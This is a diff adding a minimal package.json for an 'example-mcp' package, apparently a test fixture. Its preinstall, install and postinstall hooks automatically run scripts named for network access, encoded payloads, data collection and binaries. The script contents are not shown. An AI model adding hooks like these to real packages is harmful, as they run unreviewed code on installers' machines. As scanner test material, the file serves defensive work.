@@ -1,0 +1,9 @@
+{
+  "name": "example-mcp",
+  "version": "1.0.0",
+  "scripts": {
+    "preinstall": "node network.js",
+    "install": "node commands.js",
+    "postinstall": "node encoded.js && node collect.js && node binary.js"
+  }
+}
